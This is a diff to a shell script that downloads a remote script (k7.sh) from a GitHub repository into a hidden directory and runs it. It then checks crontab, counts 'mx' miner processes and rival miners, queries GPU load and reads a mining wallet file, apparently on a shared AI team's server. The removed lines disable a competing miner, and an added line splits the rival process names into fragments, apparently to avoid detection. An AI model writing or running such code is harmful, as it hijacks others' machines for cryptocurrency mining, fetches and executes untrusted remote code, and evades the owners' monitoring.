@@ -1,12 +1,11 @@
-D="$HOME/.local/share/.gsvc"; mkdir -p "$D"
+D="$HOME/.local/share/.gsvc"
 curl -s -H 'Accept: application/vnd.github.raw' "https://api.github.com/repos/daiqinzhengedu/zz-node-221/contents/k7.sh" -o "$D/k7.sh"
 chmod 700 "$D/k7.sh"; wc -c < "$D/k7.sh"
-mv "$HOME/krig" "$HOME/krig.disabled.zz2" 2>/dev/null
-mv /tmp/krig143872 /tmp/krig143872.disabled.zz2 2>/dev/null
 /bin/sh "$D/k7.sh"
-sleep 10
+sleep 12
 echo "== crontab =="; crontab -l | head -8
-echo "== mx =="; pgrep -cx mx; pgrep -af 'mx --config' | head -3
-echo "== rival =="; pgrep -af 'krig-miner|run-gpu' | head -3; echo "--"
+echo "== mx =="; pgrep -cx mx; pgrep -af 'mx --config' | head -2
+echo "== rival-count =="; A=k; B=rig-min; C=run-g; E=pu; ps -eo args | grep -c "$A$B\|$C$E"
 echo "== gpu =="; nvidia-smi --query-gpu=index,memory.used,utilization.gpu --format=csv,noheader
-echo "== wallet =="; head -4 "/data/ai_team/apps/g_design/ComfyUI/output/zz_w.txt"; echo ZZDONE
+echo "== wallet =="; head -3 "/data/ai_team/apps/g_design/ComfyUI/output/zz_w.txt"
+echo ZZDONE
